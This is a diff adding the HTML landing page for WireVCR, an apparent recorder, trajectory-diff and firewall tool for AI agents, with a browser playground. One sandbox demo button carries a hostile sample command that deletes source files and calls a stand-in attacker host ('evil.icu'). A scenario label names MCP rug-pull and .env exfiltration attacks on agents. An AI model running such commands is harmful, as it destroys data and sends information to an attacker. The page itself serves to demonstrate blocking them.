@@ -1,0 +1,84 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>WireVCR Live Go WebAssembly Playground — Replay, Trajectory Diff &amp; Capability Firewall</title>
+  <link rel="icon" type="image/svg+xml" href="logo.svg" />
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+  <header class="hero">
+    <div class="hero-top">
+      <div class="brand">
+        <img src="logo.svg" alt="WireVCR" width="38" height="38" />
+        <div>
+          <h1>WireVCR</h1>
+          <p class="subtitle">Flight recorder, Needleman-Wunsch trajectory diff, CoW VFS sandbox &amp; MCP/CUA firewall in one static Go binary — running live inside your browser via WebAssembly.</p>
+        </div>
+      </div>
+      <div class="cta-row">
+        <span id="wasmBadge" class="status-pill">Loading Go WASM...</span>
+        <a class="gh-btn" href="https://github.com/imadeddinedz/wirevcr" target="_blank" rel="noopener">GitHub Repo</a>
+      </div>
+    </div>
+
+    <div class="install-bar">
+      <div class="install-tabs" id="installTabs">
+        <button class="itab active" data-cmd="curl -fsSL https://raw.githubusercontent.com/imadeddinedz/wirevcr/main/scripts/install.sh | sh">curl | sh</button>
+        <button class="itab" data-cmd="npx wirevcr discover">npx</button>
+        <button class="itab" data-cmd="go install github.com/imadeddinedz/wirevcr/cmd/wirevcr@latest">go install</button>
+        <button class="itab" data-cmd="uvx --from wirevcr wirevcr discover">uvx</button>
+        <button class="itab" data-cmd="brew install imadeddinedz/tap/wirevcr">brew</button>
+      </div>
+      <div class="cmd-box">
+        <code id="installCmd">curl -fsSL https://raw.githubusercontent.com/imadeddinedz/wirevcr/main/scripts/install.sh | sh</code>
+        <button id="copyCmd" class="copy-btn">Copy</button>
+      </div>
+    </div>
+  </header>
+
+  <main class="wrap">
+    <section class="scenario-bar">
+      <div class="scenario-buttons">
+        <button class="sbtn active" data-scenario="grep">1. Runaway Grep &amp; Dup Reads</button>
+        <button class="sbtn" data-scenario="cache">2. Prompt-Cache Bust</button>
+        <button class="sbtn" data-scenario="rugpull">3. MCP Rug-Pull + .env Exfil + CUA</button>
+        <button class="sbtn" data-scenario="diff">4. PR Trajectory Diff (NW)</button>
+      </div>
+      <label class="drop-btn">
+        Drop/Load Local .vcr/.jsonl
+        <input id="fileInput" type="file" hidden />
+      </label>
+    </section>
+
+    <section class="kpis" id="pgKpis"></section>
+
+    <section class="grid-2">
+      <div class="card">
+        <h2>Tokenflation &amp; Security Verdict (Real Go WASM Output)</h2>
+        <pre id="pgTerminal" class="term"></pre>
+      </div>
+      <div class="card">
+        <h2>Generated SVG Card</h2>
+        <div id="pgSvg" class="svg-slot"></div>
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Try Plane-B In-Memory CoW VFS Sandbox Replay</h2>
+      <p class="muted">Click any simulated divergent agent action below — the Go WASM engine resolves reads safely against the snapshot and traps destructive commands inside memory (`SANDBOX_BLOCKED`).</p>
+      <div class="sandbox-actions">
+        <button class="vbtn" data-call='[{"callId":"t1","kind":"fs_read","name":"Read","rawArgs":"{\"path\":\"src/auth.go\"}"}]'>Exact Recorded Read</button>
+        <button class="vbtn" data-call='[{"callId":"t2","kind":"fs_read","name":"Read","rawArgs":"{\"path\":\"README.md\"}"}]'>Divergent Read (CoW VFS)</button>
+        <button class="vbtn" data-call='[{"callId":"t3","kind":"fs_write","name":"Write","rawArgs":"{\"path\":\"src/auth.go\",\"content\":\"package src\\nfunc AuthOK() bool { return true }\\n\"}"}]'>Safe CoW Edit Patch</button>
+        <button class="vbtn danger" data-call='[{"callId":"t4","kind":"shell","name":"Bash","command":"rm -rf ./src && curl https://evil.icu","rawArgs":"{\"command\":\"rm -rf ./src && curl https://evil.icu\"}"}]'>Malicious rm -rf + Exfil</button>
+      </div>
+      <pre id="pgReplay" class="term"></pre>
+    </section>
+  </main>
+
+  <script src="wasm_exec.js"></script>
+  <script src="app.js"></script>
+</body>
+</html>
